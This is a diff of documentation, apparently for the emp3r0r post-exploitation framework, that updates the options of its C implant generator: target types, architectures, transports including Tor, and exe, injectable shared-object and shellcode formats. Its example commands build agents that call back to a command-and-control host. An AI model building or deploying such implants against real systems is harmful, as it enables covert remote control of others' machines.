@@ -298,23 +298,23 @@ are added when enabled. The C agent uses the `c_agent_linux_...` prefix.
 
 The native C agent currently targets Linux only. It has its own `generate_c`
 command, built on demand from `core/c_agent` with a config encrypted under the
-C2's `MagicString`. `--type` selects the libc variant rather than a Go payload
-type, and `--arch` selects a C toolchain target:
+C2's `MagicString`. `--type` selects the target type (OS and libc ABI) rather
+than a Go payload type, and `--arch` selects a C toolchain target:
 
 ```bash
-generate_c --type glibc --arch amd64 --cc your.domain.com
+generate_c --type linux_glibc --arch amd64 --cc your.domain.com
 generate_c --cc your.domain.com --crypto mbedtls --gzip none
-# transports: libcurl (default), http_raw (self-contained plain HTTP),
+# transports: http_raw (default, self-contained plain HTTP), libcurl,
 # libssl (raw TCP + TLS), tor (custom SOCKS5 transport)
-generate_c --cc your.domain.com --transport http_raw
+generate_c --cc your.domain.com --transport libcurl
 generate_c --cc your.domain.com --transport libssl
-generate_c --cc abcdefghijklmnop.onion:80 --c2-channel-mode tor --allow-custom-transport --transport tor --transport-option socks5=127.0.0.1:9050
+generate_c --cc abcdefghijklmnop.onion:80 --type linux_glibc --transport tor --transport-option socks5=127.0.0.1:9050
 # resolve the C2 host over DNS-over-HTTPS
 generate_c --cc your.domain.com --doh https://1.1.1.1/dns-query
 # glibc defaults: GLIBC_VERSION=2.17 and DYNLOAD_MODE=auto for both old and new hosts
-generate_c --type glibc --arch amd64 --cc your.domain.com
+generate_c --type linux_glibc --arch amd64 --cc your.domain.com
 # musl target (Alpine and other musl hosts); dynload follows the library
-generate_c --type musl --arch arm64 --cc your.domain.com
+generate_c --type linux_musl --arch arm64 --cc your.domain.com
 # artifact formats: exe (default), so (dlopen/injection), shellcode (malasada PIC)
 # shellcode builds the shared object and runs the editable malasada producer
 generate_c --cc your.domain.com --format so
@@ -333,12 +333,13 @@ stager-run; pass it to the `stager_linux` module as `agent-pic` to embed it and
 compile out the downloader; `module_help stager_linux` lists the formats and
 embedding options.
 
-Available `--type`: `glibc`, `musl`. Available `--arch`: `amd64`, `386`, `arm`,
-`arm64`, `riscv64`. `riscv64` requires `--type musl`; `--format shellcode`
-requires `amd64` + `glibc`. Available `--transport`: `libcurl` (default,
-HTTP/HTTPS), `http_raw` (plain HTTP, no external libraries), `libssl` (plain
-HTTP plus HTTPS via libssl), `tor` (custom SOCKS5 transport), or a custom
-`transport_<name>.c` with `--allow-custom-transport`. `--doh` resolves the C2
+Available `--type`: `linux_glibc`, `linux_musl`, `windows_gnu`. Available
+`--arch`: `amd64`, `386`, `arm`, `arm64`, `riscv64` on Linux and `amd64`,
+`386`, `arm64` on Windows. `riscv64` requires `--type linux_musl`;
+`--format shellcode` requires `amd64` and `linux_glibc`. Available
+`--transport`: `http_raw` (default, plain HTTP, no external libraries),
+`libcurl` (HTTP/HTTPS), `libssl` (plain HTTP plus HTTPS via libssl), `tor`
+(custom SOCKS5 transport), or a custom `transport_<name>.c`. `--doh` resolves the C2
 host over DNS-over-HTTPS (libcurl transport uses its native DoH;
 `http_raw`/`libssl` use a runtime-loaded libcurl DoH client). The malleable HTTP
 profile is configured in `emp3r0r.json` under `malleable_c2`; an incomplete
